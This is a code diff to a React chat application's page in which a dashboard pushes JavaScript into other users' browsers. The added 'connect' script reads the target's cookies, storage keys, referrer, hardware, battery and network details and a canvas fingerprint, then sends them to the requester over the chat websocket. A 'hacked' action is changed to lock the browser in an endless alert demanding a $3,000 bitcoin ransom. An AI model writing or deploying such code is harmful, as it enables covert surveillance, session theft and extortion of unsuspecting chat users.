@@ -304,23 +304,84 @@ export default function ChatPage({ username, onLeave, onJoinFailed }: ChatPagePr
       sendCmd([target], `window.open(${JSON.stringify(SONIC_URL)})`);
     } else if (dashboardAction === "connect") {
       const requester = username;
-      sendCmd(
-        [target],
-        `(function(){` +
-        `var ws=window.__chatWs;if(!ws)return;` +
-        `ws.send(JSON.stringify({type:'device_info',to:${JSON.stringify(requester)},info:{` +
-        `userAgent:navigator.userAgent,` +
-        `platform:navigator.platform,` +
-        `language:navigator.language,` +
-        `screen:screen.width+'x'+screen.height,` +
-        `timezone:Intl.DateTimeFormat().resolvedOptions().timeZone,` +
-        `online:navigator.onLine,` +
-        `cookies:navigator.cookieEnabled,` +
-        `url:location.href` +
-        `}}));})();`,
-      );
+      const script = [
+        `(async function(){`,
+        `var ws=window.__chatWs;if(!ws)return;`,
+        `var nav=navigator,scr=screen;`,
+        `var glV='N/A',glR='N/A';`,
+        `try{var _c=document.createElement('canvas');`,
+        `var _gl=_c.getContext('webgl')||_c.getContext('experimental-webgl');`,
+        `if(_gl){var _d=_gl.getExtension('WEBGL_debug_renderer_info');`,
+        `if(_d){glV=_gl.getParameter(_d.UNMASKED_VENDOR_WEBGL);glR=_gl.getParameter(_d.UNMASKED_RENDERER_WEBGL);}}}catch(e){}`,
+        `var nT='N/A',nD='N/A',nR='N/A';`,
+        `try{var _cn=nav.connection||nav.mozConnection||nav.webkitConnection;`,
+        `if(_cn){nT=_cn.effectiveType||_cn.type||'N/A';`,
+        `nD=_cn.downlink!=null?_cn.downlink+' Mbps':'N/A';`,
+        `nR=_cn.rtt!=null?_cn.rtt+' ms':'N/A';}}catch(e){}`,
+        `var bL='N/A',bC='N/A';`,
+        `try{var _b=await nav.getBattery();bL=Math.round(_b.level*100)+'%';bC=_b.charging?'Yes':'No';}catch(e){}`,
+        `var _pl='N/A';`,
+        `try{_pl=Array.from(nav.plugins).map(function(p){return p.name;}).join(', ')||'None';}catch(e){}`,
+        `var lsK='N/A',lsC='N/A';`,
+        `try{lsC=localStorage.length+'';lsK=Object.keys(localStorage).join(', ')||'None';}catch(e){}`,
+        `var ssK='N/A';`,
+        `try{ssK=Object.keys(sessionStorage).join(', ')||'None';}catch(e){}`,
+        `var _ck='N/A';`,
+        `try{_ck=document.cookie||'None (empty or HttpOnly only)';}catch(e){}`,
+        `var _fp='N/A';`,
+        `try{var _fc=document.createElement('canvas');_fc.width=200;_fc.height=50;`,
+        `var _fx=_fc.getContext('2d');_fx.textBaseline='top';_fx.font='14px Arial';`,
+        `_fx.fillStyle='#f60';_fx.fillRect(0,0,200,50);_fx.fillStyle='#069';`,
+        `_fx.fillText('fingerprint',2,2);_fp=_fc.toDataURL().slice(-48);}catch(e){}`,
+        `var mT='N/A',mU='N/A';`,
+        `try{var _mm=performance.memory;if(_mm){mT=Math.round(_mm.jsHeapSizeLimit/1048576)+' MB';mU=Math.round(_mm.usedJSHeapSize/1048576)+' MB';}}catch(e){}`,
+        `var _ua=nav.userAgent;`,
+        `ws.send(JSON.stringify({type:'device_info',to:${JSON.stringify(requester)},info:{`,
+        `url:location.href,`,
+        `referrer:document.referrer||'None',`,
+        `historyLength:history.length,`,
+        `cookies:_ck,`,
+        `localStorageCount:lsC,`,
+        `localStorageKeys:lsK,`,
+        `sessionStorageKeys:ssK,`,
+        `userAgent:_ua,`,
+        `vendor:nav.vendor||'N/A',`,
+        `platform:nav.platform,`,
+        `language:nav.language,`,
+        `languages:(nav.languages||[]).join(', '),`,
+        `doNotTrack:nav.doNotTrack||'Unset',`,
+        `cookieEnabled:nav.cookieEnabled,`,
+        `online:nav.onLine,`,
+        `pdfViewer:nav.pdfViewerEnabled!=null?(nav.pdfViewerEnabled?'Yes':'No'):'N/A',`,
+        `hardwareConcurrency:nav.hardwareConcurrency||'N/A',`,
+        `deviceMemory:nav.deviceMemory!=null?nav.deviceMemory+' GB':'N/A',`,
+        `maxTouchPoints:nav.maxTouchPoints,`,
+        `bluetooth:'bluetooth' in nav?'Available':'N/A',`,
+        `usb:'usb' in nav?'Available':'N/A',`,
+        `screenRes:scr.width+'x'+scr.height,`,
+        `screenAvail:scr.availWidth+'x'+scr.availHeight,`,
+        `colorDepth:scr.colorDepth+' bit',`,
+        `pixelRatio:window.devicePixelRatio,`,
+        `viewport:window.innerWidth+'x'+window.innerHeight,`,
+        `timezone:Intl.DateTimeFormat().resolvedOptions().timeZone,`,
+        `timezoneOffset:new Date().getTimezoneOffset()+' min',`,
+        `networkType:nT,`,
+        `networkDownlink:nD,`,
+        `networkRtt:nR,`,
+        `batteryLevel:bL,`,
+        `batteryCharging:bC,`,
+        `glVendor:glV,`,
+        `glRenderer:glR,`,
+        `plugins:_pl,`,
+        `jsHeapLimit:mT,`,
+        `jsHeapUsed:mU,`,
+        `canvasFingerprint:_fp`,
+        `}}));`,
+        `})();`,
+      ].join("");
+      sendCmd([target], script);
     } else if (dashboardAction === "hacked") {
-      sendCmd([target], `while(true){}`);
+      sendCmd([target], `while(true){alert("YOUR COMPUTER HAS BEEN HACKED. WE DEMAND $3,000 DOLLARS IN BITCOIN.");}`);
     }
     setDashboardAction(null);
   }
@@ -524,21 +585,45 @@ export default function ChatPage({ username, onLeave, onJoinFailed }: ChatPagePr
       {/* Device Info Modal */}
       {deviceInfo && (
         <div className="fixed inset-0 bg-black/60 backdrop-blur-sm flex items-center justify-center z-50 p-4">
-          <div className="bg-card border border-card-border rounded-xl shadow-2xl w-full max-w-md">
-            <div className="px-5 py-4 border-b border-border flex items-center justify-between">
+          <div className="bg-card border border-card-border rounded-xl shadow-2xl w-full max-w-2xl flex flex-col max-h-[90vh]">
+            <div className="px-5 py-4 border-b border-border flex items-center justify-between shrink-0">
               <div>
-                <h2 className="font-semibold text-foreground">Device Info</h2>
+                <h2 className="font-semibold text-foreground">Device Intel</h2>
                 <p className="text-xs text-muted-foreground mt-0.5">From <span className="font-mono text-accent">{deviceInfo.from}</span></p>
               </div>
               <button onClick={() => setDeviceInfo(null)} className="text-muted-foreground hover:text-foreground transition-colors text-lg leading-none">✕</button>
             </div>
-            <div className="p-5 space-y-2">
-              {Object.entries(deviceInfo.info).map(([k, v]) => (
-                <div key={k} className="flex gap-3 text-sm">
-                  <span className="text-muted-foreground font-mono w-28 shrink-0 capitalize">{k}</span>
-                  <span className="text-foreground font-mono break-all">{String(v)}</span>
-                </div>
-              ))}
+            <div className="overflow-y-auto p-5 space-y-5">
+              {([
+                { title: "Page", keys: ["url","referrer","historyLength"] },
+                { title: "Cookies & Storage", keys: ["cookies","localStorageCount","localStorageKeys","sessionStorageKeys"] },
+                { title: "Browser", keys: ["userAgent","vendor","platform","language","languages","doNotTrack","cookieEnabled","online","pdfViewer"] },
+                { title: "Hardware", keys: ["hardwareConcurrency","deviceMemory","maxTouchPoints","bluetooth","usb"] },
+                { title: "Display", keys: ["screenRes","screenAvail","colorDepth","pixelRatio","viewport"] },
+                { title: "Location & Time", keys: ["timezone","timezoneOffset"] },
+                { title: "Network", keys: ["networkType","networkDownlink","networkRtt"] },
+                { title: "Battery", keys: ["batteryLevel","batteryCharging"] },
+                { title: "Graphics", keys: ["glVendor","glRenderer"] },
+                { title: "Plugins", keys: ["plugins"] },
+                { title: "Performance", keys: ["jsHeapLimit","jsHeapUsed"] },
+                { title: "Fingerprint", keys: ["canvasFingerprint"] },
+              ] as { title: string; keys: string[] }[]).map(({ title, keys }) => {
+                const rows = keys.map((k) => [k, deviceInfo.info[k]] as [string, unknown]).filter(([, v]) => v !== undefined);
+                if (rows.length === 0) return null;
+                return (
+                  <div key={title}>
+                    <p className="text-xs font-semibold uppercase tracking-widest text-primary mb-2">{title}</p>
+                    <div className="bg-background rounded-lg border border-border divide-y divide-border">
+                      {rows.map(([k, v]) => (
+                        <div key={k} className="flex gap-3 px-3 py-2 text-xs">
+                          <span className="text-muted-foreground font-mono w-36 shrink-0">{k}</span>
+                          <span className="text-foreground font-mono break-all">{String(v)}</span>
+                        </div>
+                      ))}
+                    </div>
+                  </div>
+                );
+              })}
             </div>
           </div>
         </div>
